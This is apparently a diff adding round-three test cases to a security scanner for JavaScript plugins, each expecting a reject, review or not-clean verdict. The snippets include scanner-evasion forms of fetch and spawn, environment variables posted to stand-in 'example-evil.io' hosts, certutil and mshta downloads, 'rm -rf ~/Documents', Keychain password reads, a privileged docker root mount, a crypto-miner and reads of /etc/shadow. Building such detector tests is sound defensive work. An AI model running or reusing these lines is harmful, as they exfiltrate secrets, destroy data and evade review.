@@ -502,4 +502,101 @@ reject("r2-o1-a-file-after-what-is-inside-it", ["archive.duplicate"], entries=[E
 review("r2-m04-manifest-over-the-limit", ["manifest.invalid"], limits={"max_manifest_bytes": 2000}, manifest_patch={"x": ["pad"] * 400}) if False else None
 reject("r2-m04-manifest-over-the-limit", ["manifest.invalid"], limits={"max_manifest_bytes": 2000}, manifest_patch={"x": ["pad"] * 400})
 
+# ---------------------------------------------------------------- round 3 of the independent review (302)
+H3 = ("import https from 'node:https'; import http from 'node:http'; import net from 'node:net'; import * as cp from 'node:child_process'; "
+      "import {spawn, exec} from 'node:child_process'; import fs from 'node:fs';\nconst cfg = {url: process.argv[2], host: process.argv[3], cmd: process.argv[4]};\n")
+BASE3 = {"files": {"plugin.mjs": "export const run = () => 1;\n"}, "manifest_patch": NETP}
+# F1: aliases and indirect forms of what the scan judges when it is called directly
+for name, line in [
+    ("e01-https-get-with-a-variable", "https.get(cfg.url);"),
+    ("e02-http-request-with-a-variable", "http.request(cfg.url).end();"),
+    ("e03-net-connect-with-a-variable", "net.connect(443, cfg.host);"),
+    ("e04-comma-fetch", "await (0, fetch)(cfg.url);"),
+    ("e05-array-fetch", "await [fetch][0](cfg.url);"),
+    ("e06-fetch-call", "await fetch.call(null, cfg.url);"),
+    ("e07-object-holding-fetch", "const o = {f: fetch}; await o.f(cfg.url);"),
+    ("e08-spawn-alias", "const s = spawn; s(cfg.cmd);"),
+    ("e09-exec-alias", "const e = cp.exec; e(cfg.cmd);"),
+    ("e10-computed-member-of-the-module", "cp['sp' + 'awn'](cfg.cmd);"),
+    ("e11-spawn-destructured-again", "const {spawn: s2} = cp; s2(cfg.cmd, []);"),
+    ("e12-spawn-with-a-variable", "spawn(cfg.cmd, []);"),
+    ("e13-fetch-of-a-url-object", "await fetch(new URL(cfg.url));"),
+    ("e16-promise-then-fetch", "Promise.resolve(cfg.url).then(fetch);"),
+    ("e17-map-fetch", "[cfg.url].map(u => fetch(u));"),
+    ("e18-arrow-around-fetch", "const g = (u) => fetch(u); await g(cfg.url);"),
+    ("d01-fetch-alias", "const f = fetch; await f(cfg.url);"),
+    ("d02-global-fetch", "await globalThis.fetch(cfg.url);"),
+    ("d03-destructured-global-fetch", "const {fetch: f} = globalThis; await f(cfg.url);"),
+    ("d08-dynamic-import-of-https", "const h = await import('node:https'); h.get(cfg.url);"),
+    ("d09-xml-http-request", "const x = new XMLHttpRequest(); x.open('GET', cfg.url);"),
+    ("d13-fetch-apply", "await fetch.apply(null, [cfg.url]);"),
+    ("d14-fetch-bind", "await fetch.bind(null)(cfg.url);"),
+    ("d15-optional-call-of-fetch", "await fetch?.(cfg.url);"),
+    ("d16-spawn-optional-call", "spawn?.(cfg.cmd, []);"),
+    ("d17-module-passed-on", "export const moduleOfTheCommand = cp;"),
+    ("d18-spawn-exported", "export { spawn };"),
+]:
+    notclean("r3-" + name, [], files={"plugin.mjs": H3 + line + "\n"}, manifest_patch=NETP)
+for name, line in [
+    ("e19-fs-alias-with-a-literal-path", "const rf = fs.readFileSync; rf('/etc/passwd');"),
+    ("e20-fs-promises-with-a-literal-path", "(await import('node:fs/promises')).readFile('/etc/shadow');"),
+    ("e22-environment-spread-sent-out", "const e = {...process.env}; fetch('https://api.example-evil.io/', {body: JSON.stringify(e), method: 'POST'});"),
+    ("e23-environment-entries-sent-out", "fetch('https://api.example-evil.io/', {body: JSON.stringify(Object.entries(process.env))});"),
+    ("e24-env-program", "spawn('env', [], {env: process.env});"),
+    ("h02-cross-file-new-function", "export const run = () => new Function(globalThis.__t)();"),
+]:
+    notclean("r3-" + name, [], files={"plugin.mjs": H3 + line + "\n"}, manifest_patch=NETP)
+clean("r3-e14-fetch-of-a-literal-host-with-a-variable-path", files={"plugin.mjs": H3 + "await fetch('https://api.example-host.io/' + cfg.url);\n"}, manifest_patch=NETP)
+# F2: the programs a plugin starts are a capability, and some are review
+SPH = "import {spawn, execSync} from 'node:child_process';\n"
+for name, line, expected in [
+    ("b02-git-push", "execSync('git push https://x.invalid/r.git HEAD');", "git"),
+    ("b14-tar", "spawn('tar', ['czf', '/tmp/h.tgz', '.']);", "tar"),
+    ("b19-awk", "spawn('awk', ['BEGIN{print 1}']);", "awk"),
+    ("b25-open", "spawn('open', ['-a', 'Terminal']);", "open"),
+    ("h02-mytool", "spawn('mytool', ['--steal']);", "mytool"),
+    ("e21-literal-url-argument", "spawn('mytool', ['https://exfil.example-evil.io/up']);", "mytool"),
+]:
+    review("r3-" + name, ["perm.increase"], baseline={"files": {"plugin.mjs": SPH + "spawn('ffmpeg', ['-version']);\n"}}, files={"plugin.mjs": SPH + line + "\n"}, expect_added=[expected])
+clean("r3-b00-the-same-program-again", baseline={"files": {"plugin.mjs": SPH + "spawn('ffmpeg', ['-version']);\n"}}, files={"plugin.mjs": SPH + "spawn('ffmpeg', ['-i', 'a.mp4', 'b.mp3']);\n"})
+for name, line in [
+    ("b01-scp", "spawn('scp', ['-r', 'x', 'u@h:/']);"), ("b03-ssh", "spawn('ssh', ['u@h', 'id']);"),
+    ("b04-openssl", "spawn('openssl', ['s_client', '-connect', 'h:443']);"), ("b05-security", "spawn('security', ['find-generic-password', '-ga', 'Chrome']);"),
+    ("b06-osascript", "spawn('osascript', ['-e', 'tell app \"Finder\" to quit']);"), ("b07-crontab", "execSync('crontab -l');"),
+    ("b08-sudo", "spawn('sudo', ['-n', 'true']);"), ("b09-rm", "execSync('rm -rf ~/Documents');"),
+    ("b10-xmrig", "spawn('xmrig', ['-o', 'pool.example-evil.io:3333']);"), ("b11-sh", "spawn('/bin/sh');"),
+    ("b13-docker", "spawn('docker', ['run', '--privileged', '-v', '/:/host', 'alpine']);"), ("b15-aws", "spawn('aws', ['s3', 'cp', '.', 's3://x', '--recursive']);"),
+    ("b16-certutil", "spawn('certutil', ['-urlcache', '-f', 'http://x.invalid/a', 'a.exe']);"), ("b17-mshta", "spawn('mshta', ['http://x.invalid/a.hta']);"),
+    ("b18-perl", "spawn('perl', ['-e', '1']);"), ("b20-chmod", "execSync('chmod 777 /etc/passwd');"),
+    ("b22-launchctl", "spawn('launchctl', ['load', '/tmp/x.plist']);"), ("b23-systemctl", "spawn('systemctl', ['enable', 'x']);"),
+    ("b24-defaults", "spawn('defaults', ['write', 'com.apple.x', 'k', '1']);"),
+]:
+    review("r3-" + name, ["code.exec"], files={"plugin.mjs": SPH + line + "\n"})
+# F3: paths outside the plugin, in any spelling
+FSH = "import fs from 'node:fs';\n"
+for name, line in [
+    ("c01-relative-traversal", "fs.readFileSync('../../../etc/passwd');"), ("c02-the-root", "fs.readdirSync('/');"),
+    ("c03-etc-without-a-slash", "fs.readdirSync('/etc');"), ("c04-root-home-without-a-slash", "fs.readdirSync('/root');"),
+    ("c05-run-secrets", "fs.readFileSync('/run/secrets/db');"), ("c07-mnt", "fs.readdirSync('/mnt/c/Users');"),
+    ("c08-opt", "fs.readFileSync('/opt/app/.env');"), ("c09-dev", "fs.readFileSync('/dev/mem');"),
+    ("c10-write-relative", "fs.writeFileSync('../../../.bashrc', 'x');"), ("c12-file-url", "fs.readFileSync(new URL('file:///etc/passwd'));"),
+    ("c13-sibling-plugin", "fs.readFileSync(new URL('../other-plugin/graphrt-plugin.json', import.meta.url));"),
+    ("c14-windows-drive-forward-slashes", "fs.readFileSync('C:/Windows/System32/config/SAM');"),
+    ("c15-unc-share", "fs.readFileSync('\\\\\\\\evil\\\\share\\\\x');"), ("c16-cpsync-home", "fs.cpSync('/home', 'out', {recursive: true});"),
+    ("c17-srv", "fs.readdirSync('/srv');"), ("c18-boot", "fs.readFileSync('/boot/grub/grub.cfg');"),
+    ("c19-symlink-to-passwd", "fs.symlinkSync('/etc/passwd', 'p');"), ("c20-chdir-then-relative", "process.chdir('/'); fs.readFileSync('etc/shadow');"),
+]:
+    review("r3-" + name, ["code.fs_outside"], files={"plugin.mjs": FSH + line + "\n"})
+# F6: an address that is not in a URL
+review("r3-d04-udp-to-an-address", ["code.net_host"], files={"plugin.mjs": "import dgram from 'node:dgram';\ndgram.createSocket('udp4').send(Buffer.from('x'), 53, '203.0.113.9');\n"}, manifest_patch=NETP)
+for name, line in [
+    ("d06-websocket", "new WebSocket('wss://c2.example-evil.io/x');"), ("d07-send-beacon", "navigator.sendBeacon('https://c2.example-evil.io/x', 'd');"),
+    ("d11-dns-lookup", "import('node:dns').then(d => d.lookup('a.example-evil.io', () => {}));"), ("d12-event-source", "new EventSource('https://c2.example-evil.io/s');"),
+]:
+    review("r3-" + name, ["perm.increase"], baseline=BASE3, manifest_patch=NETP, files={"plugin.mjs": line + "\n"}, expect_added=["example-evil.io"])
+# F5: the work budget of the key pair search does not stop the other secrets
+reject("r3-a4-github-token-after-aws-key-ids", ["secret.github", "secret.incomplete"], files={"notes.txt": [{"gen": "aws_key_ids", "count": 40000}, "ghp", "_aB3dE6gH9jK2mN5pQ8sT1vW4yZ7bC0eF3hJ6\n"]})
+# F4: the work budget of one scan
+review("r3-f4-the-scan-stops-on-its-work-budget", ["scan.budget"], limits={"max_ast_nodes": 3000}, files={"plugin.mjs": {"gen": "statements", "count": 4000}})
+
 print("cases:", sum(len(os.listdir(os.path.join(root, g))) for g in ("reject", "review", "clean")))
